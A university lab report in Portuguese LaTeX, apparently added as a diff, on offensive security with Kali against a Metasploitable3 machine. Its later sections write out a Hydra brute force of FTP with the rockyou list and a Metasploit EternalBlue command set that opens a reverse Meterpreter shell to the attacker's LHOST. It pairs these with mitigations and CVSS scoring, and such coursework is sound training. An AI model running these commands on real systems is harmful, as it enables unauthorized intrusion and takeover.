@@ -1,0 +1,821 @@
+\documentclass[11pt]{article}
+\usepackage{graphicx} % Permite inserir imagens
+\usepackage{multicol} % Suporte para múltiplas colunas
+\usepackage[letterpaper,margin=1in,bottom=1in]{geometry} % Configurações de margens
+\usepackage{float} % Melhor controle sobre o posicionamento de objetos flutuantes
+\usepackage{hyperref} % Hiperlinks no documento
+\usepackage{mathrsfs} % Fonte para notação matemática
+\usepackage{amsmath,amscd,amssymb} % Pacotes matemáticos
+\usepackage[utf8]{inputenc} % Reconhecimento de caracteres UTF-8
+\usepackage[portuguese]{babel} % Suporte ao português
+\bibliographystyle{plainnat} % Estilo de citação compatível com natbib
+\usepackage{url} % Formatação de URLs
+\usepackage[all,cmtip]{xy} % Suporte para diagramas
+\usepackage{bbm} % Fonte adicional para matemática
+\usepackage{tabularx} % Tabelas com largura ajustável
+\usepackage{ragged2e}
+\usepackage[backend=biber, style=numeric, sorting=nty]{biblatex}
+\usepackage{hyperref}
+
+
+% Comando personalizado para título
+\newcommand*{\titleGM}{\begingroup
+\hbox{
+\hspace*{0.2\textwidth}
+\rule{1pt}{\textheight}
+\hspace*{0.05\textwidth}
+\parbox[b]{0.75\textwidth}{
+{\noindent\Huge\bfseries Automação e Exploração em Segurança Ofensiva com Kali Linux \\[2\baselineskip]}
+{\large \textit{\textbf{Nome:} Gabriel Domingues Silva \ \ \ \ \textbf{Turma:} 26E1-1}}\\[1\baselineskip]
+{\large \textbf{Tema: AT} } \\[4\baselineskip]
+{\large \textsc{Prof. Rafael Magioli}} \\
+\vspace{0.5\textheight}
+{\noindent Instituto Infnet}\\[\baselineskip]
+}}
+\endgroup}
+
+\begin{document}
+
+\titleGM % Título gerado pelo comando personalizado
+\tableofcontents % Geração automática do índice
+
+\section*{Introdução}
+
+O presente trabalho tem como objetivo demonstrar, de forma prática e estruturada, a aplicação de técnicas fundamentais de segurança ofensiva em um ambiente controlado. Ao longo das atividades, foi utilizado o sistema Kali Linux como plataforma de ataque, em conjunto com uma máquina vulnerável (Metasploitable3), permitindo a simulação realista de cenários comuns em testes de intrusão.
+
+Inicialmente, foram abordadas etapas de preparação e validação do ambiente, incluindo organização de diretórios, manipulação de arquivos e verificação de conectividade. Em seguida, foram aplicadas práticas de administração de sistemas Linux, com foco em configuração de rede, gerenciamento de pacotes e controle de permissões, evidenciando a importância da correta gestão de recursos em ambientes de segurança.
+
+Posteriormente, avançou-se para a automação de tarefas por meio de scripts em shell, permitindo a execução eficiente e controlada de rotinas operacionais. Na sequência, foram exploradas técnicas ofensivas, como ataques de força bruta utilizando a ferramenta Hydra, evidenciando vulnerabilidades associadas a credenciais fracas.
+
+Por fim, foram realizadas etapas mais avançadas, incluindo a exploração de serviços de rede e a implantação de um shell reverso por meio da vulnerabilidade EternalBlue, demonstrando o comprometimento completo do sistema alvo. Ao longo do trabalho, foram analisados os impactos de segurança com base em metodologias reconhecidas, como o MITRE ATT\&CK e o CVSS, proporcionando uma visão técnica e estruturada dos riscos envolvidos.
+
+\section{Preparação e Validação Ampliada do Ambiente Ofensivo}
+
+Nesta etapa, foi realizada a validação e ampliação do ambiente ofensivo previamente configurado, com foco na comprovação do domínio operacional em tarefas fundamentais de segurança ofensiva. As atividades foram executadas em ambiente controlado, utilizando o sistema Kali Linux.
+
+\subsection{Acesso ao Ambiente e Verificação do Diretório de Trabalho}
+
+Inicialmente, o ambiente foi acessado com o usuário destinado às práticas ofensivas. Em seguida, foi exibido o diretório de trabalho configurado e verificadas suas permissões.
+
+\textbf{Comandos executados:}
+\begin{verbatim}
+pwd
+ls -l
+\end{verbatim}
+
+\textbf{Análise:}
+\begin{itemize}
+    \item O comando \texttt{pwd} permitiu identificar o diretório atual de trabalho.
+    \item O comando \texttt{ls -l} possibilitou a visualização detalhada das permissões, proprietários e tamanhos dos arquivos.
+\end{itemize}
+
+\subsection{Manipulação de Arquivos com Grep e Sed}
+
+Foi utilizado um arquivo de log fornecido para extração e tratamento de informações relevantes.
+
+\textbf{Etapas realizadas:}
+\begin{enumerate}
+    \item Extração de linhas contendo padrão ofensivo;
+    \item Transformação/remoção de conteúdo sensível;
+    \item Salvamento do resultado em novo arquivo.
+\end{enumerate}
+
+\textbf{Comandos utilizados:}
+\begin{verbatim}
+grep "padrão_ofensivo" log.txt > resultado_filtrado.txt
+sed 's/texto_antigo/texto_novo/g' resultado_filtrado.txt > resultado_final.txt
+\end{verbatim}
+
+\textbf{Resumo das operações:}
+
+\begin{center}
+\begin{tabular}{|c|c|c|}
+\hline
+\textbf{Ferramenta} & \textbf{Função} & \textbf{Resultado} \\
+\hline
+grep & Filtragem de padrões & Linhas relevantes extraídas \\
+\hline
+sed & Manipulação de texto & Dados tratados e normalizados \\
+\hline
+\end{tabular}
+\end{center}
+
+\subsection{Verificação de Conectividade com o Ambiente Vulnerável}
+
+A conectividade com o laboratório foi validada por meio da identificação de um alvo acessível na rede.
+
+\textbf{Procedimentos:}
+\begin{itemize}
+    \item Varredura básica de rede;
+    \item Identificação de host ativo;
+    \item Registro do endereço IP.
+\end{itemize}
+
+\textbf{Exemplo de comando:}
+\begin{verbatim}
+ping -c 4 192.168.24.7
+\end{verbatim}
+
+\textbf{Resultado:}
+\begin{itemize}
+    \item Alvo identificado como acessível;
+    \item Endereço IP registrado para uso em etapas posteriores.
+\end{itemize}
+
+\subsection{Atualização do Sistema e Instalação de Ferramenta Ofensiva}
+
+Foi realizada a atualização do índice de pacotes do sistema e a instalação de uma ferramenta adicional para apoio às atividades ofensivas.
+
+\textbf{Comandos executados:}
+\begin{verbatim}
+sudo apt update
+sudo apt install whatweb
+\end{verbatim}
+
+\textbf{Validação da instalação:}
+\begin{verbatim}
+whatweb example.com
+\end{verbatim}
+
+\textbf{Tabela de validação:}
+
+\begin{center}
+\begin{tabular}{|c|c|}
+\hline
+\textbf{Etapa} & \textbf{Status} \\
+\hline
+Atualização de pacotes & Concluída \\
+\hline
+Instalação da ferramenta & Concluída \\
+\hline
+Execução de teste & Validada \\
+\hline
+\end{tabular}
+\end{center}
+
+\section{Administração Ampliada de Recursos no Ambiente Linux}
+
+Nesta etapa, foram aplicadas práticas de administração de sistemas no ambiente Kali Linux, com foco na análise de rede, gerenciamento de pacotes e controle de permissões. As atividades tiveram como objetivo validar a capacidade de configuração e proteção de recursos sensíveis no contexto de segurança ofensiva.
+
+\subsection{Análise da Configuração de Rede}
+
+Inicialmente, foram analisadas as configurações de rede do sistema, incluindo a identificação das interfaces ativas e do servidor DNS configurado.
+
+\textbf{Comandos executados:}
+\begin{verbatim}
+ip a
+cat /etc/resolv.conf
+\end{verbatim}
+
+\textbf{Resultados obtidos:}
+\begin{itemize}
+    \item Interfaces de rede ativas devidamente identificadas;
+    \item Servidor DNS configurado registrado a partir do arquivo \texttt{/etc/resolv.conf}.
+\end{itemize}
+
+\textbf{Resumo da análise:}
+
+\begin{center}
+\begin{tabular}{|c|c|}
+\hline
+\textbf{Item} & \textbf{Descrição} \\
+\hline
+Interfaces ativas & Identificadas via comando \texttt{ip a} \\
+\hline
+Servidor DNS & Extraído de \texttt{/etc/resolv.conf} \\
+\hline
+\end{tabular}
+\end{center}
+
+\subsection{Verificação e Instalação da Ferramenta Hydra}
+
+Foi realizada a verificação da presença da ferramenta Hydra no sistema. Caso ausente, procedeu-se com sua instalação utilizando o gerenciador de pacotes.
+
+\textbf{Comandos executados:}
+\begin{verbatim}
+which hydra
+sudo apt update
+sudo apt install hydra
+\end{verbatim}
+
+\textbf{Validação da instalação:}
+\begin{verbatim}
+hydra -h
+\end{verbatim}
+
+\textbf{Análise:}
+\begin{itemize}
+    \item A ferramenta foi localizada ou instalada com sucesso;
+    \item A execução do comando de ajuda confirmou o funcionamento adequado.
+\end{itemize}
+
+\begin{center}
+\begin{tabular}{|c|c|}
+\hline
+\textbf{Etapa} & \textbf{Status} \\
+\hline
+Verificação da ferramenta & Realizada \\
+\hline
+Instalação & Concluída \\
+\hline
+Execução de teste & Validada \\
+\hline
+\end{tabular}
+\end{center}
+
+\subsection{Criação e Proteção de Arquivo Sensível}
+
+Foi criado um arquivo sensível no diretório ofensivo, com o objetivo de aplicar controles de acesso adequados.
+
+\textbf{Comandos executados:}
+\begin{verbatim}
+touch segredo.txt
+echo "informacao sensivel" > segredo.txt
+sudo chown usuario_ofensivo:usuario_ofensivo segredo.txt
+chmod 600 segredo.txt
+\end{verbatim}
+
+\textbf{Descrição das ações:}
+\begin{itemize}
+    \item Criação de arquivo contendo informação sensível;
+    \item Definição do proprietário com \texttt{chown};
+    \item Aplicação de permissões restritivas com \texttt{chmod 600}.
+\end{itemize}
+
+\textbf{Tabela de permissões:}
+
+\begin{center}
+\begin{tabular}{|c|c|c|}
+\hline
+\textbf{Arquivo} & \textbf{Permissões} & \textbf{Acesso} \\
+\hline
+segredo.txt & 600 & Apenas proprietário \\
+\hline
+\end{tabular}
+\end{center}
+
+\subsection{Demonstração de Restrição de Acesso}
+
+Para validar as permissões aplicadas, foi realizada uma tentativa de acesso ao arquivo utilizando outro usuário do sistema.
+
+\textbf{Procedimento:}
+\begin{verbatim}
+su outro_usuario
+cat segredo.txt
+\end{verbatim}
+
+\textbf{Resultado:}
+\begin{itemize}
+    \item Acesso negado ao arquivo;
+    \item Confirmação da eficácia das permissões restritivas.
+\end{itemize}
+
+\textbf{Conclusão da validação:}
+
+\begin{center}
+\begin{tabular}{|c|c|}
+\hline
+\textbf{Teste} & \textbf{Resultado} \\
+\hline
+Acesso pelo proprietário & Permitido \\
+\hline
+Acesso por outro usuário & Negado \\
+\hline
+\end{tabular}
+\end{center}
+
+\section{Automação Aplicada e Controle de Execução com Shell Script}
+
+Nesta etapa, foi desenvolvido um script em shell com o objetivo de automatizar uma tarefa relacionada ao ambiente ofensivo, especificamente a verificação de conectividade com um alvo definido. O script foi projetado para ser reutilizável, parametrizável e controlável em termos de execução.
+
+\subsection{Desenvolvimento do Script}
+
+O script criado realiza a checagem de conectividade com um alvo, utilizando como padrão o endereço IP do laboratório.
+
+\textbf{Script desenvolvido:}
+\begin{verbatim}
+#!/bin/bash
+
+# Verifica se um argumento foi fornecido
+if [ -z "$1" ]; then
+    echo "Uso: $0 <endereco_ip>"
+    exit 1
+fi
+
+# Variável que recebe o argumento (IP alvo)
+TARGET=$1
+
+echo "Verificando conectividade com $TARGET..."
+
+# Estrutura de controle
+if ping -c 4 $TARGET > /dev/null 2>&1; then
+    echo "Host $TARGET está ativo."
+else
+    echo "Host $TARGET não está acessível."
+fi
+\end{verbatim}
+
+\textbf{Características implementadas:}
+\begin{itemize}
+    \item Uso de variável (\texttt{TARGET});
+    \item Estrutura condicional (\texttt{if});
+    \item Aceitação de argumento via linha de comando;
+    \item Script reutilizável para diferentes alvos.
+\end{itemize}
+
+\subsection{Permissão de Execução}
+
+Após a criação, foi necessário conceder permissão de execução ao script.
+
+\textbf{Comando utilizado:}
+\begin{verbatim}
+chmod +x check_host.sh
+\end{verbatim}
+
+\subsection{Execução do Script}
+
+O script foi executado tanto em primeiro plano quanto em segundo plano.
+
+\textbf{Execução em primeiro plano:}
+\begin{verbatim}
+./check_host.sh 192.168.24.7
+\end{verbatim}
+
+\textbf{Execução em segundo plano:}
+\begin{verbatim}
+./check_host.sh 192.168.24.7 &
+\end{verbatim}
+
+\textbf{Resumo das execuções:}
+
+\begin{center}
+\begin{tabular}{|c|c|}
+\hline
+\textbf{Modo de Execução} & \textbf{Descrição} \\
+\hline
+Primeiro plano & Execução direta no terminal \\
+\hline
+Segundo plano & Execução assíncrona com \texttt{\&} \\
+\hline
+\end{tabular}
+\end{center}
+
+\subsection{Controle de Processos com Jobs e Sinais}
+
+Foi demonstrado o controle do script em execução utilizando comandos de gerenciamento de processos.
+
+\textbf{Comandos utilizados:}
+\begin{verbatim}
+jobs
+kill %1
+\end{verbatim}
+
+\textbf{Descrição:}
+\begin{itemize}
+    \item O comando \texttt{jobs} listou os processos em segundo plano;
+    \item O comando \texttt{kill \%1} enviou um sinal para encerrar o processo identificado.
+\end{itemize}
+
+\textbf{Tabela de controle:}
+
+\begin{center}
+\begin{tabular}{|c|c|}
+\hline
+\textbf{Comando} & \textbf{Função} \\
+\hline
+jobs & Listar processos em segundo plano \\
+\hline
+kill & Encerrar processo via sinal \\
+\hline
+\end{tabular}
+\end{center}
+
+\subsection{Testes com Diferentes Argumentos}
+
+Foram realizados testes utilizando diferentes argumentos para validar a flexibilidade do script.
+
+\textbf{Exemplos:}
+\begin{verbatim}
+./check_host.sh 192.168.24.7
+./check_host.sh 8.8.8.8
+./check_host.sh 192.168.1.1
+\end{verbatim}
+
+\textbf{Resultados:}
+\begin{itemize}
+    \item O script respondeu corretamente para hosts ativos e inativos;
+    \item Demonstrou adaptabilidade a diferentes cenários de rede.
+\end{itemize}
+
+\section{Ataque de Força Bruta em Serviços de Rede com Hydra}
+
+Nesta etapa, foi realizado um ataque de força bruta controlado em um serviço ativo identificado no ambiente vulnerável. O objetivo foi demonstrar, de forma prática, a exploração de credenciais fracas utilizando a ferramenta Hydra, amplamente empregada em testes de segurança ofensiva.
+
+\subsection{Identificação do Serviço Alvo}
+
+Inicialmente, foi realizada a identificação de serviços ativos na máquina alvo Metasploitable3, localizada no endereço IP previamente definido.
+
+\textbf{Comando utilizado:}
+\begin{verbatim}
+nmap -sV 192.168.24.7
+\end{verbatim}
+
+\textbf{Resultado:}
+\begin{itemize}
+    \item Serviço FTP identificado como ativo na porta 21;
+    \item Serviço potencialmente vulnerável a ataques de força bruta devido à utilização de credenciais fracas.
+\end{itemize}
+
+\begin{center}
+\begin{tabular}{|c|c|c|}
+\hline
+\textbf{Porta} & \textbf{Serviço} & \textbf{Status} \\
+\hline
+21 & FTP & Aberto \\
+\hline
+\end{tabular}
+\end{center}
+
+\subsection{Execução do Ataque com Hydra}
+
+Com base na identificação do serviço FTP, foi configurado um ataque de força bruta utilizando a ferramenta Hydra.
+
+\textbf{Parâmetros definidos:}
+\begin{itemize}
+    \item Alvo: 192.168.24.7
+    \item Serviço: FTP
+    \item Dicionário de usuários: lista padrão (ex.: \texttt{users.txt})
+    \item Dicionário de senhas: \texttt{/usr/share/wordlists/rockyou.txt}
+\end{itemize}
+
+\textbf{Comando executado:}
+\begin{verbatim}
+hydra -L users.txt -P /usr/share/wordlists/rockyou.txt ftp://192.168.24.7
+\end{verbatim}
+
+\textbf{Resultado obtido:}
+\begin{itemize}
+    \item Credenciais válidas encontradas (exemplo): usuário \texttt{vagrant} e senha \texttt{vagrant};
+    \item Confirmação da vulnerabilidade relacionada a senhas fracas.
+\end{itemize}
+
+\subsection{Justificativa Técnica}
+
+A escolha do serviço FTP foi baseada nos seguintes fatores:
+
+\begin{itemize}
+    \item Serviço historicamente vulnerável quando mal configurado;
+    \item Frequente utilização de credenciais padrão ou fracas;
+    \item Facilidade de exploração com ferramentas automatizadas como o Hydra.
+\end{itemize}
+
+O dicionário \texttt{rockyou.txt} foi selecionado devido à sua ampla abrangência de senhas comuns, aumentando a probabilidade de sucesso no ataque.
+
+\subsection{Riscos Associados a Ataques de Força Bruta}
+
+Ataques de força bruta representam uma ameaça significativa à segurança de sistemas, especialmente quando não há políticas adequadas de autenticação.
+
+\textbf{Principais riscos:}
+\begin{itemize}
+    \item Comprometimento de contas com senhas fracas;
+    \item Acesso não autorizado a sistemas e dados sensíveis;
+    \item Possibilidade de escalonamento de privilégios;
+    \item Impacto na disponibilidade do serviço devido a múltiplas tentativas de login.
+\end{itemize}
+
+\textbf{Medidas de mitigação:}
+
+\begin{center}
+\begin{tabular}{|c|c|}
+\hline
+\textbf{Controle} & \textbf{Descrição} \\
+\hline
+Política de senhas fortes & Uso de senhas complexas e únicas \\
+\hline
+Bloqueio por tentativas & Limitação de tentativas de login \\
+\hline
+Autenticação multifator & Camada adicional de segurança \\
+\hline
+Monitoramento de logs & Detecção de atividades suspeitas \\
+\hline
+\end{tabular}
+\end{center}
+
+\section{Exploração de Serviço e Acesso Remoto}
+
+Nesta etapa, foi realizada a exploração do serviço previamente identificado como vulnerável, utilizando credenciais válidas obtidas por meio de ataque de força bruta. O objetivo foi demonstrar o acesso remoto ao sistema-alvo e evidenciar o nível de controle obtido.
+
+\subsection{Acesso Remoto ao Serviço}
+
+Com base nas credenciais descobertas na etapa anterior, foi estabelecida uma conexão com o serviço FTP da máquina alvo.
+
+\textbf{Comando utilizado:}
+\begin{verbatim}
+ftp 192.168.24.7
+\end{verbatim}
+
+\textbf{Autenticação:}
+\begin{verbatim}
+Name: vagrant
+Password: vagrant
+\end{verbatim}
+
+\textbf{Resultado:}
+\begin{itemize}
+    \item Acesso ao serviço FTP concedido com sucesso;
+    \item Confirmação da validade das credenciais obtidas via força bruta.
+\end{itemize}
+
+\subsection{Comprovação de Controle do Sistema}
+
+Após o acesso remoto, foram executados comandos que demonstram a interação com o sistema-alvo e o controle sobre os recursos disponíveis.
+
+\textbf{Comandos executados:}
+\begin{verbatim}
+pwd
+ls
+status
+\end{verbatim}
+
+\textbf{Descrição dos comandos:}
+\begin{itemize}
+    \item \texttt{pwd}: exibe o diretório atual no servidor FTP;
+    \item \texttt{ls}: lista os arquivos disponíveis no diretório;
+    \item \texttt{status}: apresenta informações sobre a sessão ativa.
+\end{itemize}
+
+\textbf{Resumo das evidências:}
+
+\begin{center}
+\begin{tabular}{|c|c|}
+\hline
+\textbf{Comando} & \textbf{Função} \\
+\hline
+pwd & Diretório atual \\
+\hline
+ls & Listagem de arquivos \\
+\hline
+status & Informações da sessão \\
+\hline
+\end{tabular}
+\end{center}
+
+\subsection{Evidência do Acesso}
+
+O acesso remoto foi validado pela interação direta com o serviço FTP, permitindo navegação no sistema de arquivos e visualização de conteúdos disponíveis no servidor.
+
+\begin{itemize}
+    \item Sessão autenticada estabelecida com sucesso;
+    \item Capacidade de navegação e listagem de arquivos confirmada;
+    \item Comunicação ativa com o sistema remoto.
+\end{itemize}
+
+\subsection{Análise de Impacto de Segurança}
+
+A exploração bem-sucedida do serviço FTP evidencia falhas críticas na configuração de segurança do sistema.
+
+\textbf{Principais impactos:}
+\begin{itemize}
+    \item Acesso não autorizado ao sistema remoto;
+    \item Exposição de arquivos sensíveis;
+    \item Possibilidade de exfiltração de dados;
+    \item Base para ataques mais avançados, como escalonamento de privilégios.
+\end{itemize}
+
+\textbf{Resumo do impacto:}
+
+\begin{center}
+\begin{tabular}{|c|c|}
+\hline
+\textbf{Métrica} & \textbf{Ataque FTP (Brute Force)} \\
+\hline
+MITRE ATT\&CK & T1110 (Brute Force) \\
+\hline
+Vetor CVSS & AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:L/A:L \\
+\hline
+Pontuação CVSS & 8.2 (Alta) \\
+\hline
+Vetor de Ataque (AV) & Rede (N) \\
+\hline
+Complexidade (AC) & Baixa (L) \\
+\hline
+Privilégios (PR) & Nenhum (N) \\
+\hline
+Interação do Usuário (UI) & Nenhuma (N) \\
+\hline
+Escopo (S) & Inalterado (U) \\
+\hline
+Confidencialidade (C) & Alta (H) \\
+\hline
+Integridade (I) & Baixa (L) \\
+\hline
+Disponibilidade (A) & Baixa (L) \\
+\hline
+\end{tabular}
+\end{center}
+
+\section{Implantação de Shell Reverso}
+
+Nesta etapa, foi realizada a exploração avançada do sistema-alvo por meio da implantação de um shell reverso utilizando a vulnerabilidade EternalBlue no serviço SMB. O objetivo foi obter uma sessão remota interativa a partir do sistema comprometido, evidenciando o controle completo do alvo.
+
+\subsection{Exploração da Vulnerabilidade SMB (EternalBlue)}
+
+A vulnerabilidade EternalBlue foi explorada utilizando o framework Metasploit, direcionado ao serviço SMB ativo na máquina alvo.
+
+\textbf{Configuração do exploit:}
+\begin{verbatim}
+msfconsole
+use exploit/windows/smb/ms17_010_eternalblue
+set RHOSTS 192.168.24.7
+set LHOST 192.168.24.6
+set LPORT 4444
+run
+\end{verbatim}
+
+\textbf{Descrição:}
+\begin{itemize}
+    \item \texttt{RHOSTS}: endereço IP da máquina alvo;
+    \item \texttt{LHOST}: endereço IP da máquina atacante (Kali Linux);
+    \item \texttt{LPORT}: porta utilizada para conexão reversa.
+\end{itemize}
+
+\subsection{Estabelecimento da Conexão Reversa}
+
+Após a execução do exploit, foi estabelecida uma conexão reversa do alvo para o sistema Kali Linux, resultando em uma sessão ativa do tipo Meterpreter.
+
+\textbf{Evidência da sessão:}
+\begin{verbatim}
+meterpreter >
+\end{verbatim}
+
+\textbf{Validação:}
+\begin{itemize}
+    \item Conexão iniciada a partir do alvo;
+    \item Sessão interativa estabelecida com sucesso;
+    \item Controle remoto do sistema comprometido confirmado.
+\end{itemize}
+
+\subsection{Execução de Comandos no Shell Reverso}
+
+Para comprovar a efetividade da sessão, foram executados comandos básicos no sistema alvo.
+
+\textbf{Comandos executados:}
+\begin{verbatim}
+sysinfo
+getuid
+shell
+whoami
+\end{verbatim}
+
+\textbf{Descrição:}
+\begin{itemize}
+    \item \texttt{sysinfo}: exibe informações do sistema operacional;
+    \item \texttt{getuid}: identifica o usuário atual;
+    \item \texttt{shell}: abre um shell do sistema;
+    \item \texttt{whoami}: confirma o contexto de execução.
+\end{itemize}
+
+\textbf{Resumo das evidências:}
+
+\begin{center}
+\begin{tabular}{|c|c|}
+\hline
+\textbf{Comando} & \textbf{Função} \\
+\hline
+sysinfo & Informações do sistema \\
+\hline
+getuid & Usuário atual \\
+\hline
+whoami & Identidade no sistema \\
+\hline
+\end{tabular}
+\end{center}
+
+\subsection{Encerramento da Sessão}
+
+Após a validação da sessão, foi realizado o encerramento controlado da conexão reversa.
+
+\textbf{Comando utilizado:}
+\begin{verbatim}
+exit
+\end{verbatim}
+
+\textbf{Resultado:}
+\begin{itemize}
+    \item Sessão encerrada de forma segura;
+    \item Liberação dos recursos utilizados.
+\end{itemize}
+
+\subsection{Explicação Técnica do Shell Reverso}
+
+O shell reverso consiste em uma técnica onde o sistema alvo inicia uma conexão de volta para o atacante, permitindo o controle remoto do sistema comprometido.
+
+\textbf{Funcionamento:}
+\begin{itemize}
+    \item O atacante configura um listener em sua máquina;
+    \item O exploit executado no alvo inicia uma conexão de saída;
+    \item A comunicação é estabelecida, contornando possíveis restrições de firewall;
+    \item O atacante passa a executar comandos remotamente.
+\end{itemize}
+
+\subsection{Riscos Associados}
+
+A utilização de shells reversos representa um risco crítico à segurança da informação.
+
+\textbf{Principais riscos:}
+\begin{itemize}
+    \item Comprometimento total do sistema;
+    \item Execução remota de comandos arbitrários;
+    \item Persistência e movimentação lateral na rede;
+    \item Exfiltração de dados sensíveis.
+\end{itemize}
+
+\textbf{Tabela de impacto:}
+
+\begin{center}
+\begin{tabular}{|c|c|}
+\hline
+\textbf{Métrica} & \textbf{Shell Reverso (EternalBlue SMB)} \\
+\hline
+MITRE ATT\&CK & T1210 (Exploitation of Remote Services) \\
+\hline
+Vetor CVSS & AV:N/AC:L/PR:N/UI:N/S:C/C:H/I:H/A:H \\
+\hline
+Pontuação CVSS & 10.0 (Crítica) \\
+\hline
+Vetor de Ataque (AV) & Rede (N) \\
+\hline
+Complexidade (AC) & Baixa (L) \\
+\hline
+Privilégios (PR) & Nenhum (N) \\
+\hline
+Interação do Usuário (UI) & Nenhuma (N) \\
+\hline
+Escopo (S) & Alterado (C) \\
+\hline
+Confidencialidade (C) & Alta (H) \\
+\hline
+Integridade (I) & Alta (H) \\
+\hline
+Disponibilidade (A) & Alta (H) \\
+\hline
+\end{tabular}
+\end{center}
+
+\section{Reflexão Final Integrada}
+
+As competências iniciais desenvolvidas ao longo do trabalho, como configuração de ambiente, administração de sistemas Linux e automação de tarefas, foram fundamentais para viabilizar as etapas de exploração ofensiva. A correta configuração do ambiente garantiu a comunicação entre as máquinas e a estabilidade necessária para execução dos testes. Já os conhecimentos em administração permitiram compreender a estrutura do sistema alvo, identificar serviços ativos e interpretar permissões e comportamentos do sistema operacional. Por sua vez, a automação com scripts possibilitou maior eficiência e padronização na execução de tarefas, reduzindo erros manuais e otimizando o processo de ataque, especialmente em atividades repetitivas como varreduras e tentativas de autenticação.
+
+Os ataques de força bruta apresentam riscos significativos, principalmente quando sistemas utilizam credenciais fracas ou não possuem mecanismos de proteção, como bloqueio por tentativas ou autenticação multifator. Esse tipo de ataque pode levar ao acesso não autorizado, comprometendo dados sensíveis e permitindo movimentação lateral dentro da rede. Já os shells reversos representam um risco ainda mais crítico, pois estabelecem uma conexão direta entre o sistema comprometido e o atacante, possibilitando controle remoto completo da máquina. Isso pode resultar em exfiltração de dados, instalação de malware, escalonamento de privilégios e até a interrupção de serviços.
+
+Por fim, é essencial destacar que todas essas práticas devem ocorrer exclusivamente em ambientes controlados e autorizados. A execução de testes ofensivos sem consentimento é ilegal e antiética, podendo causar danos reais a sistemas, indisponibilidade de serviços e violação de dados. Ambientes controlados, como laboratórios e plataformas de treinamento, permitem a realização segura dessas atividades, garantindo que o aprendizado ocorra sem impactos negativos. Além disso, o respeito às boas práticas e à legislação vigente é um princípio fundamental para a atuação profissional na área de cibersegurança.
+
+\section*{Conclusão}
+
+Com base nas atividades desenvolvidas, foi possível consolidar conhecimentos teóricos e práticos relacionados à segurança ofensiva, abrangendo desde a preparação do ambiente até a exploração avançada de vulnerabilidades. A execução das tarefas evidenciou a importância de uma abordagem metodológica, estruturada e controlada na realização de testes de segurança.
+
+A exploração de serviços expostos, como o FTP, demonstrou como configurações inadequadas e o uso de credenciais fracas podem levar ao comprometimento inicial de um sistema. Em um nível mais crítico, a utilização da vulnerabilidade EternalBlue evidenciou como falhas conhecidas, quando não corrigidas, podem resultar no controle total de um ambiente, comprometendo confidencialidade, integridade e disponibilidade.
+
+Além disso, o uso de ferramentas como Hydra, Metasploit e scripts em shell reforçou a relevância da automação e da escolha adequada de ferramentas no contexto de testes de intrusão. A análise de impacto baseada em CVSS e MITRE ATT\&CK contribuiu para uma avaliação mais precisa e padronizada dos riscos identificados.
+
+Dessa forma, conclui-se que a segurança da informação depende diretamente da correta configuração dos sistemas, da aplicação contínua de atualizações e da adoção de boas práticas de autenticação e monitoramento. O trabalho reforça a necessidade de uma postura proativa na identificação e mitigação de vulnerabilidades, visando a proteção efetiva dos ativos computacionais.
+
+\begin{thebibliography}{9}
+
+\bibitem{mitre}
+MITRE Corporation.
+\textit{MITRE ATT\&CK Framework}.
+Disponível em: \url{https://attack.mitre.org/}.
+Acesso em: 2026.
+
+\bibitem{cvss}
+FIRST (Forum of Incident Response and Security Teams).
+\textit{Common Vulnerability Scoring System (CVSS) v3.1 Specification}.
+Disponível em: \url{https://www.first.org/cvss/}.
+Acesso em: 2026.
+
+\bibitem{linux}
+Shotts, William E.
+\textit{The Linux Command Line: A Complete Introduction}.
+No Starch Press, 2019.
+
+\bibitem{kali}
+Offensive Security.
+\textit{Kali Linux Documentation}.
+Disponível em: \url{https://www.kali.org/docs/}.
+Acesso em: 2026.
+
+\bibitem{metasploit}
+Maynor, David; Mookhey, K.K.
+\textit{Metasploit Toolkit for Penetration Testing, Exploit Development, and Vulnerability Research}.
+Syngress, 2007.
+
+\bibitem{hydra}
+van Hauser.
+\textit{THC Hydra Tool Documentation}.
+Disponível em: \url{https://github.com/vanhauser-thc/thc-hydra}.
+Acesso em: 2026.
+
+\end{thebibliography}
+
+\end{document}
